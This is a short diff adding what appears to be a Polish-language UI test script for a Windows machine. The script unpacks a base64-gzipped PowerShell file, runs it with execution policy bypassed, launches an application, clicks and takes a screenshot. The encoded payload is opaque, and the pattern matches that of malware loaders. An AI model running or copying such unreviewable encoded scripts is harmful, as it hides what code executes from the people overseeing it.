@@ -1,0 +1,11 @@
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rsz\dane.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICDt8N2sCA2RhbmUucHMxAI1TwU7bQBC9+ytGllvbAlsOKNCCckhJoyIhQIQWtUkEa3tCN7F3rfW6BCgX1IpvQHxGbxW3Jv/VsUlpQJHaPays2fdm5r0ZW2+VkqoZaS7FvsIBKhQRNuyOlpltDApRvUDbsbJlS7iXYIWNXTzz9sIhRhrCc43dPlhiE5y58AETsUxh3fV3cazfECh3rNDdhO72nt/iijBSnfc3NrYUMo2PEcfpZAnX3j7Tn8HKXBe+wl6hvd0iSR7IbZ4g8Y4U19hMkllq6i104cqwdMNubfRaEjJ1gYJjzulmJERSoeizY+XABdjNJCxSe9neV3KII227lwa0wbR0z8p7F/FwchtxhMn3ye30bno//Tm5mX779WN67Q+zUxNWg/LU5ihZketzX4+1CcFc2KcwO6taMKE2T1gJaq97R2zEoiGCYDGkkhpOe4plUmnojmTGWR9egsL8QjNwaq4fy2hswnpZ+3mm/fedw4/AgRT3xn7IhQlr9frqmvFPw+ezRGx6PeKYQiXHnDffgJrvk24KvYDLv9VjJUOBPRraCKzjBwecWhAsWcflPBaN7JA24k/ZTIaKiXM/iwfmsq0VTu8mNzbtSQe1tyWFRqHB2yGiYkm1FAuI4HWIyVL4JAX62zFx+ICjAu8DSwoEs1s+HBI+p/Xun6gTUQa248aqaVwZD1qGSDwodTzYV69mHKwa/2Ngq5jeP/OL7KqtPHGrAvUGPElLp9LRFxNWgtkpV5c3AuM04mCR4gOMCpUjeG2pIqQ0ebkVbUq8y1IKtzCPUMRcnM5KWHxpabPMW7VHf+whT7HRjalVTV99mwa85gV1L6jZFW6H5bqaSAV0niLXCVYiXb8Zx+8kteJY3H3kNaMI83xBhVczHslxFktx/S1ZCG38Bl1+Sy13BAAA')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rsz\dane.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rsz\dane.ps1').Length
+XX
+limit 200
+psu powershell -NoProfile -ExecutionPolicy Bypass -File C:\rsz\dane.ps1
+psu Start-Process 'C:\Users\Test\AppData\Local\Programs\regulated-space\RegulatedSpace.exe'
+czekaj 12
+klik 145 119
+czekaj 3
+zrzut
